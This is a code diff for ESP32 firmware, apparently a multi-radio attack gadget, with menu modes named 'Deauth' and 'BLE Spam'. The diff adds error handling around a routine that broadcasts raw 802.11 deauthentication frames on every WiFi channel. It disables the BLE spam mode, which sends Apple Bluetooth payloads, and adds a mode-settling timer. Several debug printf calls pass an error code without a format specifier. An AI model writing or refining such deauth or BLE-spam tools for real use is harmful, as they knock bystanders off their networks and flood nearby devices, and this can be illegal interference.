@@ -39,13 +39,24 @@ uint8_t deauthPacket[DEAUTH_PACKET_SIZE] = {
 static bool wifiInit = false;
 
 void initDeauth() {
-  deinitBLESpam(); // Ensure BLE Spam is deinitialized before starting Deauth
   if (!wifiInit) {
     Serial.printf("initDeauth()\n");
     wifi_init_config_t cfg = WIFI_INIT_CONFIG_DEFAULT();
-    esp_wifi_init(&cfg);
-    esp_wifi_set_mode(WIFI_MODE_STA);
-    esp_wifi_start();
+    esp_err_t err = esp_wifi_init(&cfg);
+    if (err != ESP_OK) {
+      Serial.printf("Failed to initialize WiFi\n", err);
+      return;
+    }
+    err = esp_wifi_set_mode(WIFI_MODE_STA);
+    if (err != ESP_OK) {
+      Serial.printf("Failed to set WiFi mode\n", err);
+      return;
+    }
+    err = esp_wifi_start();
+    if (err != ESP_OK) {
+      Serial.printf("Failed to start WiFi\n", err);
+      return;
+    }
     wifiInit = true;
   }
 }
@@ -53,8 +64,14 @@ void initDeauth() {
 void deinitDeauth() {
   if (wifiInit) {
     Serial.printf("deinitDeauth()\n");
-    esp_wifi_stop();
-    esp_wifi_deinit();
+    esp_err_t err = esp_wifi_stop();
+    if (err != ESP_OK) {
+      Serial.printf("Failed to stop WiFi\n", err);
+    }
+    err = esp_wifi_deinit();
+    if (err != ESP_OK) {
+      Serial.printf("Failed to deinitialize WiFi\n", err);
+    }
     wifiInit = false;
   }
 }
@@ -73,8 +90,13 @@ void broadcastDeauth() {
   initDeauth();
   // broadcast deauth on all channels (or scan first to get BSSIDs)
   for (int ch = 1; ch <= DEAUTH_CHANNEL_MAX; ch++) {
-    esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
-    esp_wifi_80211_tx(WIFI_IF_STA, deauthPacket, DEAUTH_PACKET_SIZE, false);
+    esp_err_t err = esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
+    if (err != ESP_OK) {
+      Serial.printf("Failed to set WiFi channel\n", err);
+      return;
+    }
+    err = esp_wifi_80211_tx(WIFI_IF_STA, deauthPacket, DEAUTH_PACKET_SIZE, false);
+    if (err != ESP_OK) Serial.printf("tx err: %d\n", err);
     delay(1);
   }
 }
@@ -133,7 +155,6 @@ static const int apple_payload_count = sizeof(apple_payloads) / sizeof(apple_pay
 static bool bleInit = false;
 
 void initBLESpam() {
-  deinitDeauth();
   if (!bleInit) {
     Serial.printf("initBLESpam()\n");
     BLEDevice::init(getRandomBLEName());
@@ -241,7 +262,7 @@ void initialize_MultiMode() {
 }
 
 void initialize_Radios() {
-  if (current == ACTIVE_MODE && current_Mode != BLE_SPAM_MODULE) {
+  if (current == ACTIVE_MODE && current_Mode != BLE_SPAM_MODULE && current_Mode != DEAUTH_MODULE) {
     initialize_MultiMode();
   } else if (current == DEACTIVE_MODE) {
     RadioA.powerDown();
@@ -258,7 +279,7 @@ static const uint8_t RADIUS   = 3;
 static const uint8_t DOT_Y    = 64 - 6;
 
 static const char* kMenuLabels[] = {
-  "WiFi", "Video TX", "RC", "BLE", "Bluetooth", "USB Wireless", "Zigbee", "NRF24", "Deauth", "BLE Spam"
+  "WiFi", "Video TX", "RC", "BLE", "Bluetooth", "USB Wireless", "Zigbee", "NRF24", "Deauth"
 };
 static const int kMenuCount = sizeof(kMenuLabels)/sizeof(kMenuLabels[0]);
 
@@ -495,10 +516,10 @@ void menuToggleActive() {
 void checkMode() {
   if (ChangeRequested) {
     ChangeRequested = false;
-    current_Mode = static_cast<OperationMode>((current_Mode == 0) ? 9 : (current_Mode - 1));
+    current_Mode = static_cast<OperationMode>((current_Mode == 0) ? 8 : (current_Mode - 1));
   } else if (ChangeRequested1) {
     ChangeRequested1 = false;
-    current_Mode = static_cast<OperationMode>((current_Mode + 1) % 10);
+    current_Mode = static_cast<OperationMode>((current_Mode + 1) % 9);
   }
 }
 
@@ -545,30 +566,48 @@ void setModeColour(OperationMode mode) {
 }
 
 void loop() {
+  
   checkMode();
+  
   static Operation     lastActivity = current;
   static OperationMode lastFocus    = current_Mode;
-  if (current_Mode != lastFocus) {
+  static unsigned long lastModeChange = 0;
+  static const unsigned long MODE_SETTLE_MS = 500;
 
-    if (lastFocus == DEAUTH_MODULE) {
+  // Detect mode change and reset the settle timer
+  if (current_Mode != lastFocus) {
+    lastFocus = current_Mode;
+    lastModeChange = millis();
+    // Don't do anything else yet — wait for the mode to settle
+    return;
+  }
+
+  // Wait until the mode has been stable for MODE_SETTLE_MS
+  if (millis() - lastModeChange < MODE_SETTLE_MS) {
+    return;
+  }
+
+  // Mode has settled — now do the heavy deinit/init for the new mode
+  static OperationMode settledMode = (OperationMode)255;
+  if (current_Mode != settledMode) {
+
+    if (settledMode == DEAUTH_MODULE) {
       deinitDeauth();
     }
 
-    if (current_Mode == BLE_SPAM_MODULE) {
-      RadioA.powerDown();
-      RadioB.powerDown();
-      RadioC.powerDown();
-      initBLESpam();
-    }
-
-    if (lastFocus == BLE_SPAM_MODULE) {
+    /*if (settledMode == BLE_SPAM_MODULE) {
       deinitBLESpam();   // see below
     }
 
+    if (current_Mode == BLE_SPAM_MODULE) {
+      initBLESpam();
+    }*/
+
     int fromIdx = menuIndexFromMode(lastFocus);
     int toIdx   = menuIndexFromMode(current_Mode);
+
     animateToMenu(fromIdx, toIdx);
-    lastFocus = current_Mode;
+    settledMode = current_Mode;
 
     bool nowActive = (current == ACTIVE_MODE);
     if (nowActive) {
@@ -605,7 +644,7 @@ void loop() {
     }
 
     if (current_Mode == BLE_SPAM_MODULE) {
-      sendApplePayload();
+      //sendApplePayload();
       return;
     }
 
